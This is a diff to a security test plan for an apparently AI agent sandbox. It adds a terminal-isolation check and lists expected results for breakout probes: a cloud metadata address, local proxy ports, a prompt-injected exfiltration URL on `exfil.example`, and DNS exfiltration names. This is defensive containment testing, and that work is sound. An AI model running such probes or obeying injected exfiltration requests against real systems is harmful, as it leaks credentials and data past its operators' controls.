@@ -449,6 +449,7 @@ uploads the report. OPS-05 points the same checks at staging.
 | 15 | agent | `fallocate -l 2G` on the 1 GiB volume fails; above 95% new sessions get `DISK_FULL`; allowed again within 60 s of the delete |
 | 24 | agent | requests through every port listening on 127.0.0.1 (the browser proxy among them), plain and CONNECT, with no credential and a guessed one: `407` from the browser proxy, nothing passed on (RUN-06; RUN-16's network namespace makes the connection itself fail) |
 | 25 | agent | the agent's browser opens `169.254.169.254` (refused by the runner) and `metadata.breakout.test` over HTTP and HTTPS (refused by the gateway, reason `metadata`): errors that name the host, no path in any log. Then prompt injection: it opens `https://exfil.example/?d=<marker>` as a page would tell it to; the gateway refuses it (`not_allowed`) and logs it, nothing reaches the capture server, no log line holds the query (RUN-06) |
+| 26 | terminal | in a session's terminal (a member's shell on a PTY, in bubblewrap): `ls /proc` lists at most 10 processes and none is the runner or tini; process 1's environment and the shell's hold no `NEXGILE_RUNNER_*` variable, GitHub token or `ghs_` value; `NEXGILE_SANDBOX=bwrap`; `/data/config` shows nothing (RUN-07) |
 | 28 | agent | CONNECT to `1.1.1.1`, `telnet://github.com:22`, `github.com:8443`: refused |
 | 29 | process | `x-<random>.exfil.example`: the resolver never saw the name |
 | 30 | agent | platform-api's internal routes without the runner's token: 401, none 2xx |
@@ -456,7 +457,7 @@ uploads the report. OPS-05 points the same checks at staging.
 | 32 | agent | 300 parallel tunnels: 256 open, the rest 503 `limit`; `/health` 200; a new request within 10 s after |
 | 33 | process | the gateway stopped: a command's request fails within 5 s, `/health` stays 200, works within 10 s of the restart |
 
-RUN-16 adds checks 16 to 23 and 34 to 36; RUN-07 and RUN-17 add 26 and 27.
+RUN-16 adds checks 16 to 23 and 34 to 36; RUN-17 adds 27.
 
 ## Running the checks
 
